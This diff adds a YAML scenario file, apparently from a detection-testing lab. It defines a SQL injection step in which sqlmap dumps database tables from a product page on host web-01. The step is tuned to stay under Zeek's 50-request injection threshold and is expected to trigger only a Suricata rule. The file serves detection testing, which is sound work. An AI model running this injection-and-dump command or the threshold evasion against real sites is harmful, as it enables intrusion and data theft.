@@ -1,0 +1,9 @@
+title: Web injection
+kind: attack
+technique: T1190
+description: sqlmap finds the injectable product page and reads the lab tables. The run stays below the 50 requests that Zeek's own injection notice needs.
+source: attacker
+target: web-01
+command: [sqlmap, -u, "http://{web-01}/products?id=1", --batch, --flush-session, "--technique=UE", --dump]
+cleanup: [rm, -rf, /root/.local/share/sqlmap]
+expect: { suricata: [9000002], zeek: [] }
